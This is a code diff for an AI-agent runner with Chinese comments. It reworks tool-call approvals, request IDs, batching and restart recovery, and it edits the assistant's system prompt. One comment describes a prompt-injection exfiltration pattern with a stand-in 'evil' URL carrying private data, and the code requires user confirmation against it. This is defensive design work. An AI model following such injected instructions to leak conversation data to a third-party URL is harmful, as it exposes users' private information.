@@ -118,6 +118,10 @@ export class Runner {
   /// 用户确认后正在执行的服务端工具调用（callId → 所属对话、取消用的信号）
   private inflight = new Map<string, { convId: string; abort: AbortController }>();
   private sliceDeadline = 0;
+  /// 正在执行的这一步工具（对话 → 执行中用的那份任务）。库里每次读出来的都是拷贝：
+  /// 执行期间来的确认、设备结果要写在这一份上，否则这一步收尾保存时会把它们盖掉，任务就一直等下去
+  private batches = new Map<string, RunRecord>();
+  private currentRun(convId: string): RunRecord | null { return this.batches.get(convId) ?? this.store.run(convId); }
 
   constructor(private h: RunHost) {}
 
@@ -246,6 +250,7 @@ export class Runner {
     const a = this.active.get(convId);
     a?.abort.abort(new Error("cancelled"));
     for (const [id, x] of this.inflight) if (x.convId === convId) { x.abort.abort(new Error("cancelled")); this.inflight.delete(id); }
+    this.batches.delete(convId); // 晚到的结果不能把取消了的任务写回来
     // 取消不经过 finish()：流式的那份在这里放掉
     this.live.delete(convId);
     const run = this.store.run(convId);
@@ -261,44 +266,53 @@ export class Runner {
     }
   }
 
+  // 只有旧任务和旧回执都没有标识时才兼容。重复交付已结算项仍然幂等。
+  staleApproval(convId: string, callId: string, requestId?: string) {
+    return this.currentRun(convId)?.pending.some(p =>
+      p.kind === "approval" && p.callId === callId && p.requestId !== requestId);
+  }
+
   /// 手机端工具的结果
-  toolResult(convId: string, callId: string, r: ToolResultRecord): { ok: true } | { error: string } {
-    const run = this.store.run(convId);
+  toolResult(convId: string, callId: string, r: ToolResultRecord, requestId?: string): { ok: true } | { error: string } {
+    const run = this.currentRun(convId);
     if (!run) return { error: "任务已经结束" };
     const p = run.pending.find((x) => x.callId === callId);
     if (!p) return { ok: true }; // 重复回传，忽略
     if (p.kind !== "client_tool") return { error: "请先确认工具调用" };
+    if (p.requestId !== requestId) return { error: "工具请求已变化，请刷新页面或升级客户端" };
     if (!r.isError && p.name === "create_file" && run.drafts) {
       const args = parseJSONObject(p.arguments);
       if (args) finishPdfDraft(run.drafts, args);
     }
-    run.results[callId] = { text: truncate(r.text || ""), isError: !!r.isError, files: r.files ?? null };
+    run.results[callId] = { requestId, text: truncate(r.text || ""), isError: !!r.isError, files: r.files ?? null };
     run.pending = run.pending.filter((x) => x.callId !== callId);
-    this.logTool(run, p.name, "client", this.elapsed(callId), !!r.isError);
+    this.logTool(run, p.name, "client", this.elapsed(p.requestId ?? callId), !!r.isError);
     this.afterPendingChange(run);
     return { ok: true };
   }
 
   /// 用户对服务端工具的确认
-  async approval(convId: string, callId: string, approved: boolean): Promise<{ ok: true } | { error: string }> {
-    const run = this.store.run(convId);
+  async approval(convId: string, callId: string, approved: boolean, requestId?: string): Promise<{ ok: true } | { error: string }> {
+    const run = this.currentRun(convId);
     if (!run) return { error: "任务已经结束" };
-    const p = run.pending.find((x) => x.callId === callId && x.kind === "approval");
+    const p = run.pending.find((x) => x.callId === callId && x.kind === "approval" && requestId === x.requestId);
     if (!p) return { ok: true };
     run.pending = run.pending.filter((x) => x.callId !== callId);
     if (!approved) {
       run.results[callId] = { text: REJECTED, isError: true };
-      this.logTool(run, p.name, "server", this.elapsed(callId), true);
+      this.logTool(run, p.name, "server", this.elapsed(p.requestId ?? callId), true);
       this.afterPendingChange(run);
       return { ok: true };
     }
+    this.callStarted.delete(p.requestId ?? callId);
     // 确认后在后台执行（可能耗时），先把状态改回运行中。执行期间这个调用既不在 pending 里也还没有结果：
     // 记在 inflight 里，其他调用先完成时不能就此继续下一步（afterPendingChange 会等它）
     run.status = this.t("调用工具 {name}…", { name: p.name });
     this.store.saveRun(run);
     this.h.emit({ type: "run", convId, run });
     const abort = new AbortController();
-    this.inflight.set(callId, { convId, abort });
+    const key = JSON.stringify([convId, callId]);
+    this.inflight.set(key, { convId, abort });
     let res: ToolOutput | Delegated;
     const before = { ...run.drafts };
     let tool: AgentToolDef | undefined;
@@ -313,9 +327,9 @@ export class Runner {
     } catch (e) {
       res = { text: `工具执行出错：${(e as Error)?.message ?? e}`, isError: true };
     } finally {
-      if (this.inflight.get(callId)?.abort === abort) this.inflight.delete(callId);
+      if (this.inflight.get(key)?.abort === abort) this.inflight.delete(key);
     }
-    const fresh = this.store.run(convId);
+    const fresh = this.currentRun(convId);
     if (!fresh || fresh.logId !== run.logId || abort.signal.aborted) return { ok: true };
     // 只合并该调用修改过的草稿，保留并行审批期间其他文件的更新。
     for (const key of new Set([...Object.keys(before), ...Object.keys(run.drafts ?? {})])) {
@@ -326,12 +340,12 @@ export class Runner {
     }
     if (res instanceof Delegated) {
       const call = this.delegate(fresh, p, res);
-      this.callStarted.set(callId, Date.now());
+      this.callStarted.set(call.requestId ?? callId, Date.now());
       this.afterPendingChange(fresh);
       this.h.emit({ type: "client_call", convId, call });
       return { ok: true };
     }
-    fresh.results[callId] = { text: truncate(res.text), isError: !!res.isError, createdTable: res.createdTable, files: res.files ?? null };
+    fresh.results[callId] = toolRecord(res);
     if (tool?.untrusted) fresh.tainted = true;
     this.logTool(fresh, p.name, "server", Date.now() - t0, !!res.isError);
     this.afterPendingChange(fresh);
@@ -344,6 +358,12 @@ export class Runner {
   }
 
   private afterPendingChange(run: RunRecord) {
+    // 这一步还有工具在执行：只记下来，做完后由主循环决定接着跑还是等
+    if (this.batches.get(run.convId) === run) return this.publish(run);
+    if (run.pending.length === 0) {
+      const lost = this.executing(run).filter((id) => !this.inflight.has(JSON.stringify([run.convId, id])));
+      for (const id of lost) run.results[id] = { text: "工具执行被中断（服务重启），没有拿到结果。如有需要请重试。", isError: true };
+    }
     if (run.pending.length === 0 && this.executing(run).length === 0) {
       this.flushResults(run);
       run.state = "running";
@@ -358,6 +378,24 @@ export class Runner {
     }
   }
 
+  /// 存盘并把最新的调用状态（已有结果的、等确认的）发给客户端
+  private publish(run: RunRecord) {
+    this.store.saveRun(run);
+    this.h.emit({ type: "run", convId: run.convId, run }, false);
+  }
+
+  /// 一步的工具执行完之后：全都有结果时写进对话，返回 true（可以接着请求模型）；
+  /// 还有等确认、等设备或确认后正在执行的，返回 false
+  private settleCalls(run: RunRecord): boolean {
+    if (run.pending.length || this.executing(run).length) {
+      this.afterPendingChange(run);
+      return false;
+    }
+    this.flushResults(run);
+    this.store.saveRun(run);
+    return true;
+  }
+
   /// 定时触发的任务没有人在场：等确认或等设备超过 SCHEDULED_WAIT_MS 就不再等，
   /// 把没有结果的调用记为未执行，让模型收尾。否则任务一直挂着，同一个定时任务之后每次都被跳过
   expireWaiting(now = Date.now()) {
@@ -366,7 +404,7 @@ export class Runner {
       if (now - run.updatedAt < SCHEDULED_WAIT_MS) continue;
       for (const p of run.pending) {
         run.results[p.callId] = { text: p.kind === "approval" ? UNCONFIRMED : DEVICE_AWAY, isError: true };
-        this.logTool(run, p.name, p.kind === "approval" ? "server" : "client", this.elapsed(p.callId), true);
+        this.logTool(run, p.name, p.kind === "approval" ? "server" : "client", this.elapsed(p.requestId ?? p.callId), true);
       }
       run.pending = [];
       this.afterPendingChange(run);
@@ -391,17 +429,18 @@ export class Runner {
     // 时间片用完后不再启动新的（已让出的任务由下一次 alarm 接手）
     if (Date.now() > this.sliceDeadline) return [...this.active.values()].map((a) => a.promise);
     for (const run of this.store.runs()) {
-      // 等确认的任务：确认后正在执行的调用如果不在这个进程里（服务重启了），记为中断，任务继续
-      if (run.state !== "running" && run.pending.length === 0) {
-        const lost = this.executing(run).filter((id) => !this.inflight.has(id));
-        if (lost.length) {
+      if (this.active.has(run.convId) || this.batches.has(run.convId)) continue;
+      if (run.state !== "running") {
+        // 即便仍有其它待审批项，也要结算重启时丢失的执行。
+        const lost = this.executing(run).filter(id => !this.inflight.has(JSON.stringify([run.convId, id])));
+        if (lost.length || (!run.pending.length && run.calls.length && !this.executing(run).length)) {
           for (const id of lost) run.results[id] = { text: "工具执行被中断（服务重启），没有拿到结果。如有需要请重试。", isError: true };
           this.afterPendingChange(run);
         }
         continue;
       }
-      if (run.state !== "running" || this.active.has(run.convId)) continue;
       this.recover(run);
+      if (run.state !== "running") continue;
       const abort = new AbortController();
       const promise = this.drive(run.convId, abort.signal, run.logId).finally(() => this.active.delete(run.convId));
       this.active.set(run.convId, { abort, promise });
@@ -422,14 +461,13 @@ export class Runner {
       this.h.emit({ type: "message_deleted", convId: run.convId, messageId: last.id });
     }
     if (!run.calls.length) return;
-    let changed = false;
-    for (const c of run.calls) {
-      if (run.results[c.id] || run.pending.some((p) => p.callId === c.id)) continue;
-      run.results[c.id] = { text: "工具执行被中断（服务重启），没有拿到结果。如有需要请重试。", isError: true };
-      changed = true;
+    // 最后一次 publish 也可能恰好已保存全部结果。无论是否有中断，都走同一结算路径。
+    for (const id of this.executing(run)) {
+      if (!this.inflight.has(JSON.stringify([run.convId, id]))) {
+        run.results[id] = { text: "工具执行被中断（服务重启），没有拿到结果。如有需要请重试。", isError: true };
+      }
     }
-    if (changed && run.pending.length === 0) this.flushResults(run);
-    if (changed) this.store.saveRun(run);
+    this.settleCalls(run);
   }
 
   private async drive(convId: string, signal: AbortSignal, logId?: string | null) {
@@ -700,8 +738,7 @@ export class Runner {
       if (signal.aborted) return;
       run = this.store.run(convId);
       if (!run) return;
-      if (run.pending.length) {
-        this.afterPendingChange(run);
+      if (!this.settleCalls(run)) {
         // 需要用户处理时，执行的设备不在线就推送给它；确认只要有任何设备在线就行
         const actionable = !run.localLibraryId ? run.pending : run.pending.filter(p => p.confirm || !["note_create", "note_append"].includes(p.name));
         if (!actionable.length) return;
@@ -715,18 +752,30 @@ export class Runner {
         }
         return;
       }
-      this.flushResults(run);
-      this.store.saveRun(run);
     }
   }
 
   /// 执行一步里的全部工具调用：服务端工具并行执行，手机端工具和需要确认的调用放进 pending
   private async executeCalls(run: RunRecord, tools: AgentToolDef[], signal: AbortSignal) {
+    this.batches.set(run.convId, run);
+    try { await this.runCalls(run, tools, signal); }
+    finally { if (this.batches.get(run.convId) === run) this.batches.delete(run.convId); }
+  }
+
+  private async runCalls(run: RunRecord, tools: AgentToolDef[], signal: AbortSignal) {
     const s = this.config.settings;
     const tainted = run.tainted; // 只看之前步骤读到的内容：同一批调用是模型同时发出的，不受这一批结果影响
     const jobs: Promise<void>[] = [];
-    let newlyTainted = false;
     let knownHosts: Set<string> | undefined;
+    let completed = 0;
+    let trailing: ReturnType<typeof setTimeout> | undefined;
+    let drafts = { ...run.drafts };
+    const notify = () => {
+      trailing = undefined;
+      if (!signal.aborted && this.batches.get(run.convId) === run) {
+        this.h.emit({ type: "run", convId: run.convId, run }, false);
+      }
+    };
 
     for (const call of run.calls) {
       const tool = tools.find((t) => t.name === call.name);
@@ -738,17 +787,17 @@ export class Runner {
         continue;
       }
       const guarded = !!tool.sideEffect && !tool.reversible && tainted;
+      const scope = tool.external ? null : this.h.scopeApproval?.(run.convId, tool, args);
       // 读网页本身没有副作用，但网址可以把对话内容带出去（注入的指令让模型访问 https://evil/?q=<隐私>）。
-      // 不只是 fetch_webpage：自定义工具、只读的 MCP 工具参数里的网址一样检查
+      // 不只是 fetch_webpage：自定义工具、只读的 MCP 工具参数里的网址一样检查；命中风险时强制确认。
       let exfil: string | null = null;
-      if (tainted && !tool.sideEffect) {
+      if (tainted && (tool.external || !tool.sideEffect)) {
         knownHosts ??= this.knownHosts(run.convId);
         for (const u of urlsIn(args)) {
           exfil = exfilRisk(u, knownHosts);
           if (exfil) break;
         }
       }
-      const scope = this.h.scopeApproval?.(run.convId, tool, args);
       const confirm = !!scope || s.confirmAllTools || guarded || !!exfil || !!tool.needsApproval?.(args);
       const detail = (guarded ? this.t("⚠️ 这一轮读取过网页或外部内容，为防止其中夹带的指令，有副作用的操作需要你确认。") + "\n\n" : "")
         + (exfil ? this.t("⚠️ 这一轮读取过网页或外部内容。这个网址{reason}，可能把对话内容带给第三方，请确认。", { reason: this.trE(exfil) }) + "\n\n" : "")
@@ -756,13 +805,13 @@ export class Runner {
         + prettyArgs(call.arguments);
 
       if (tool.where === "client") {
-        run.pending.push({ callId: call.id, name: call.name, arguments: call.arguments, kind: "client_tool", confirm, detail, ...this.device(call.name, run.convId) });
+        run.pending.push({ requestId: crypto.randomUUID(), callId: call.id, name: call.name, arguments: call.arguments, kind: "client_tool", confirm, detail, ...this.device(call.name, run.convId) });
         continue;
       }
       if (confirm) {
         const bound = tool.prepareApproval?.(args);
         run.pending.push({
-          callId: call.id, name: call.name, kind: "approval",
+          requestId: crypto.randomUUID(), callId: call.id, name: call.name, kind: "approval",
           arguments: bound ? JSON.stringify(bound.args) : call.arguments,
           detail: bound ? bound.detail + "\n\n" + detail : detail,
           ...this.approver(run.convId),
@@ -770,28 +819,42 @@ export class Runner {
         continue;
       }
       jobs.push((async () => {
-        this.setStatus(run, `调用工具 ${call.name}…`);
+        if (!jobs.length) this.setStatus(run, `调用工具 ${call.name}…`);
         const t0 = Date.now();
         const out = await span(`工具 ${call.name}`, () => this.runServerTool(tool, call, run, signal));
-        if (signal.aborted) return;
+        if (signal.aborted || this.batches.get(run.convId) !== run) return;
         if (!(out instanceof Delegated)) this.logTool(run, call.name, "server", Date.now() - t0, !!out.isError, false);
         if (out instanceof Delegated) {
           this.delegate(run, { callId: call.id, name: call.name, arguments: call.arguments }, out);
+          this.store.saveRun(run);
           return;
         }
-        run.results[call.id] = { text: truncate(out.text), isError: !!out.isError, createdTable: out.createdTable, files: out.files ?? null };
-        if (tool.untrusted) newlyTainted = true;
+        run.results[call.id] = toolRecord(out);
+        // 和结果一起存盘：服务中途重启时，已经读到外部内容这件事不能丢
+        if (tool.untrusted) run.tainted = true;
+        const changed = [...new Set([...Object.keys(drafts), ...Object.keys(run.drafts ?? {})])]
+          .some(k => drafts[k] !== run.drafts?.[k]);
+        this.store.saveToolResult(run, call.id, changed);
+        if (changed) drafts = { ...run.drafts };
+        // 首项和倍增点立即发。中间的多项合并，最慢一项未完成时也能看到进度。
+        ++completed;
+        if ((completed & (completed - 1)) === 0) {
+          if (trailing !== undefined) clearTimeout(trailing);
+          notify();
+        } else if (trailing === undefined) trailing = setTimeout(notify, 250);
       })());
     }
-    await Promise.all(jobs);
+    // 此刻所有同步检查已结束，快照包含整批 pending 和无效参数结果。
+    if (jobs.length) this.store.saveRun(run);
+    try { await Promise.all(jobs); }
+    finally { if (trailing !== undefined) clearTimeout(trailing); }
     if (signal.aborted || this.store.run(run.convId)?.logId !== run.logId) {
       if (run.logId) this.pendingToolLogs.delete(run.logId);
       return;
     }
-    if (newlyTainted) run.tainted = true;
     // 每个 pending 都要通知客户端
     for (const p of run.pending) {
-      this.callStarted.set(p.callId, Date.now());
+      this.callStarted.set(p.requestId ?? p.callId, Date.now());
       this.h.emit({ type: "client_call", convId: run.convId, call: p });
     }
     this.store.saveRun(run);
@@ -800,7 +863,7 @@ export class Runner {
 
   private delegate(run: RunRecord, source: Pick<PendingCall, "callId" | "name" | "arguments">, out: Delegated) {
     const args = out.args ? JSON.stringify(out.args) : source.arguments;
-    const call: PendingCall = { callId: source.callId, name: source.name, arguments: args,
+    const call: PendingCall = { requestId: crypto.randomUUID(), callId: source.callId, name: source.name, arguments: args,
       kind: "client_tool", confirm: false, detail: prettyArgs(args), ...this.device(source.name, run.convId) };
     run.pending.push(call);
     return call;
@@ -815,7 +878,8 @@ export class Runner {
 
   /// 某台设备断开了：交给它的确认改成哪台设备都行，重新通知（在线的设备接着弹框）
   releaseApprovals(deviceId: string) {
-    for (const run of this.store.runs()) {
+    for (const saved of this.store.runs()) {
+      const run = this.batches.get(saved.convId) ?? saved;
       let changed = false;
       for (const p of run.pending) {
         if (p.kind === "approval" && p.deviceId === deviceId) { p.deviceId = null; p.deviceName = null; changed = true; }
@@ -890,9 +954,10 @@ export class Runner {
       if (!r && !cancelled) continue;
       const m = newMessage("tool", {
         text: r?.text ?? "工具调用已取消，未执行。",
-        toolCallId: c.id, toolName: c.name, isError: r ? r.isError : true,
+        toolCallId: c.id, toolRequestId: r?.requestId, toolName: c.name, isError: r ? r.isError : true,
         createdTable: r?.createdTable,
         files: r?.files?.length ? r.files : null,
+        ...(r?.attachments?.length ? { attachments: r.attachments } : {}),
       });
       this.store.upsertMessage(run.convId, m);
       this.h.emit({ type: "message", convId: run.convId, message: m });
@@ -1106,7 +1171,8 @@ export class Runner {
 - 记忆只存关于用户本人的事（身份、偏好、对你的要求、习惯、私人看法、近期状态）。关于人、组织、项目的客观事实写进笔记页面：先用 note_search 找到对应页面，再用 note_append / note_edit 写进对应的小节（注明日期），没有页面时用 note_create 新建。
 - 结构相同、要长期累积的记录（开销、客户、订单、库存、读书清单等）放在表格里：用 table_list 看有哪些表，table_insert / table_update 写入；问到数量、合计、平均、筛选时用 table_query（可以分组汇总）算出准确数字，不要凭记忆估算。
 - 用户要 Word、Excel、PPT、PDF 等文件时，用 create_file 生成，文件会直接显示在对话里，回复中简要说明即可，不必重复全文。
-- 用户要 Markdown、文字稿、文档（整理图片或资料的内容、总结、译文、报告等）而没有指定 Word / PDF 等格式时，有 note_create 就用它存进笔记库，用户可以直接打开阅读、继续编辑；只有用户明确说要附件、要下载或发给别人的 .md / .txt 文件时，才用 create_file 生成。
+- 用户要 Markdown、文字稿、文档（整理图片或资料的内容、总结、译文、报告等）而没有指定 Word / PDF 等格式时，有 note_create 就用它存进笔记库，用户可以直接打开阅读、继续编辑；只有用户明确说要「md 文件」、要附件、要下载或发给别人的 .md / .txt 文件时，才用 create_file 生成。
+- 用户指定了文件格式就只生成那些格式，不要换成别的格式，也不要另外附上没要的格式。生成的文件已经以卡片显示在对话里，回复中写文件名即可，不要编造下载链接或文件路径。
 - 涉及“附近”“到某地多久”等位置问题时，先用定位和地图工具获取真实信息。日历、提醒事项、定位、剪贴板等工具在用户手机上执行，可能需要等用户确认。
 - 用户消息开头的 <context>…</context> 由系统附加（发送时的本地时间、可能相关的记忆），不是用户写的；回答时以最新一条的时间为准。
 - 用户可以设置定时任务（schedule_task），到点后由你自动执行并推送结果。
@@ -1159,7 +1225,8 @@ How to work:
 - Memory is only for things about the user themselves (identity, preferences, requests to you, habits, personal opinions, short-term status). Objective facts about people, organizations and projects go into note pages: find the page with note_search, then add them to the matching section with note_append / note_edit (with the date); if there is no page, create one with note_create.
 - Records of the same shape that keep growing (expenses, customers, orders, inventory, reading lists…) belong in tables: see what exists with table_list and write with table_insert / table_update. For counts, totals, averages and filtering use table_query (it can group and aggregate) to get exact numbers instead of estimating.
 - When the user wants a Word, Excel, PowerPoint or PDF file, create it with create_file. The file shows up in the chat, so just describe it briefly instead of repeating the content.
-- When the user wants Markdown, a write-up or a document (the content of images or sources organized, a summary, a translation, a report…) without naming a format such as Word or PDF, and note_create is available, save it to the notes library with note_create so the user can open, read and keep editing it. Use create_file for a .md / .txt file only when the user explicitly asks for an attachment, or a file to download or send to someone.
+- When the user wants Markdown, a write-up or a document (the content of images or sources organized, a summary, a translation, a report…) without naming a format such as Word or PDF, and note_create is available, save it to the notes library with note_create so the user can open, read and keep editing it. Use create_file for a .md / .txt file only when the user explicitly asks for a .md file, an attachment, or a file to download or send to someone.
+- When the user names file formats, create exactly those formats: do not substitute another one or add formats they did not ask for. Generated files already appear in the chat as cards, so refer to them by filename and never make up download links or file paths.
 - For questions like "nearby" or "how long to get there", get real data from the location and map tools first. Calendar, reminders, location and clipboard tools run on the user's phone and may need the user's confirmation.
 - The <context>…</context> at the start of user messages is added by the system (local time when sent, possibly relevant memories); the user did not write it. Use the time in the latest one.
 - The user can set up scheduled tasks (schedule_task); you run them automatically when they are due and push the result.
@@ -1369,6 +1436,12 @@ const STEP_RETRIES = 2;
 const abortableSleep = (ms: number, signal: AbortSignal) => new Promise<void>((resolve, reject) => {
   const t = setTimeout(resolve, ms);
   signal.addEventListener("abort", () => { clearTimeout(t); reject(new Error("aborted")); }, { once: true });
+});
+
+/// 工具的输出 → 任务记录里的一条结果
+const toolRecord = (out: ToolOutput): ToolResultRecord => ({
+  text: truncate(out.text), isError: !!out.isError, createdTable: out.createdTable, files: out.files ?? null,
+  ...(out.attachments?.length ? { attachments: out.attachments } : {}),
 });
 
 /// 工具要交给客户端执行；args 有值时换用这份参数
